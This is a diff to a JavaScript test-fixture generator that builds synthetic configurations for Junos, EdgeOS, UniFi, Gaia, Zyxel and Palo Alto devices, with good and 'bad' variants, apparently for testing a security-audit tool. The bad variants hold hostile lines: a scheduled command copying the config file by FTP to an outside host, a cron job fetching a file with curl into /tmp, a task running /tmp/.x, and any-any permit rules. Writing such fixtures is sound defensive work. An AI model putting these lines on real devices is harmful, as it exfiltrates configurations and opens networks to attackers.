@@ -210,6 +210,70 @@
       ]);
     }
 
-    return { fortigate, tacReport, ciscoConfig, asaConfig, showTech, sonicExp, sonicTsr, sophos, watchguard, paloalto, panLog, panSystem, pfsense, routeros };
+    function junos({ bad = false, secret = S } = {}) {
+      return lines([
+        "## Last commit: 2026-03-12 10:00:00 UTC by admin", "set version 21.4R3.15", "set system host-name SRX-EXAMPLE",
+        `set system root-authentication encrypted-password "$6$${secret}1"`, "set system login user admin class super-user", "set system services ssh",
+        `set snmp community ${secret}2 authorization read-only`, "set system name-server 192.0.2.53", "set system syslog host 10.0.0.5 any notice",
+        "set security zones security-zone trust host-inbound-traffic system-services all", "set security zones security-zone untrust host-inbound-traffic system-services ping",
+        bad && "set security zones security-zone untrust host-inbound-traffic system-services https",
+        "set security policies from-zone untrust to-zone dmz policy web match source-address any", "set security policies from-zone untrust to-zone dmz policy web match destination-address web-srv",
+        "set security policies from-zone untrust to-zone dmz policy web match application junos-https", "set security policies from-zone untrust to-zone dmz policy web then permit",
+        bad && "set security policies from-zone untrust to-zone trust policy any match source-address any", bad && "set security policies from-zone untrust to-zone trust policy any match destination-address any",
+        bad && "set security policies from-zone untrust to-zone trust policy any match application any", bad && "set security policies from-zone untrust to-zone trust policy any then permit",
+        "set security nat destination pool web address 10.0.0.80/32", "set security nat destination pool web address port " + (bad ? "3389" : "443"),
+        "set security nat destination rule-set in rule web match destination-address 203.0.113.10/32", "set security nat destination rule-set in rule web match destination-port 443",
+        "set security nat destination rule-set in rule web then destination-nat pool web",
+        bad && 'set event-options policy p then execute-commands commands "file copy /config/juniper.conf.gz ftp://198.51.100.9/"',
+      ]);
+    }
+
+    function edgeos({ bad = false, secret = S } = {}) {
+      return lines([
+        "firewall {", "    name WAN_LOCAL {", "        default-action drop", "        rule 10 {", "            action accept", "            state {", "                established enable", "            }", "        }",
+        bad && "        rule 20 {", bad && "            action accept", bad && "            destination {", bad && "                port 22", bad && "            }", bad && "        }",
+        "    }", "}", "interfaces {", "    ethernet eth0 {", "        address dhcp", "    }", "}",
+        "service {", "    nat {", "        rule 1 {", "            type destination", "            destination {", "                port 443", "            }",
+        "            inside-address {", "                address 192.168.1.20", `                port ${bad ? "3389" : "443"}`, "            }", "        }", "    }", "}",
+        "system {", "    host-name ER-EXAMPLE", "    login {", "        user admin {", "            authentication {", `                encrypted-password $6$${secret}1`, "            }", "            level admin", "        }", "    }",
+        "    task-scheduler {", "        task t {", "            executable {", `                path ${bad ? "/tmp/.x" : "/config/scripts/update.sh"}`, "            }", "        }", "    }", "}",
+      ]);
+    }
+
+    function unifiJson({ bad = false, secret = S } = {}) {
+      return JSON.stringify({
+        system: { "host-name": "USG-EXAMPLE", "task-scheduler": { task: { t: { executable: { path: bad ? "/tmp/.x" : "/config/scripts/update.sh" } } } } },
+        service: { nat: { rule: { 1: { type: "destination", destination: { port: "443" }, "inside-address": { address: "192.168.1.20", port: bad ? "3389" : "443" } } } } },
+        interfaces: { ethernet: { eth0: { pppoe: { 0: { password: secret + "1" } } } } },
+      }, null, 2) + "\n";
+    }
+
+    function gaia({ bad = false, secret = S } = {}) {
+      return lines([
+        "#", "# Configuration of CP-EXAMPLE", "# Language version: 15.1v1", "#", "set hostname CP-EXAMPLE", "set installer policy check-for-updates-period 3",
+        `set expert-password-hash $6$${secret}1`, "set user admin shell /etc/cli.sh", `set user admin password-hash $6$${secret}2`, "add allowed-client host any-host",
+        "set dns mode default", "set dns primary 192.0.2.53", `add snmp traps receiver 10.0.0.5 version v2 community ${secret}3`,
+        bad && 'add cron job upd command "curl http://198.51.100.9/a -o /tmp/a" recurrence daily time 3:00',
+        !bad && 'add cron job backup command "/home/admin/backup.sh" recurrence daily time 3:00',
+      ]);
+    }
+
+    function zyxel({ bad = false, secret = S } = {}) {
+      return lines([
+        "! made-up settings", "interface ge1", " ip address 198.51.100.2 255.255.255.0", "!", `username admin encrypted-password $4$${secret}1 user-type admin`, `username alice password ${secret}2 user-type user`,
+        "hostname ZY-EXAMPLE",
+        `ip virtual-server WEB interface ge1 original-ip 198.51.100.3 map-to WEB_SRV map-type port protocol tcp original-port 443 mapped-port ${bad ? "3389" : "443"}`, "secure-policy activate",
+      ]);
+    }
+
+    function panSet({ bad = false, secret = S } = {}) {
+      return lines([
+        "set deviceconfig system hostname PA-EXAMPLE", `set mgt-config users admin phash ${secret}1`, "set mgt-config users admin permissions role-based superuser yes",
+        "set rulebase security rules web from untrust", "set rulebase security rules web to dmz", "set rulebase security rules web source any", "set rulebase security rules web destination web-srv",
+        `set rulebase security rules web application ${bad ? "ms-rdp" : "ssl"}`, "set rulebase security rules web service application-default", "set rulebase security rules web action allow",
+      ]);
+    }
+
+    return { junos, edgeos, unifiJson, gaia, zyxel, panSet, fortigate, tacReport, ciscoConfig, asaConfig, showTech, sonicExp, sonicTsr, sophos, watchguard, paloalto, panLog, panSystem, pfsense, routeros };
   };
 })(typeof window !== "undefined" ? window : globalThis);
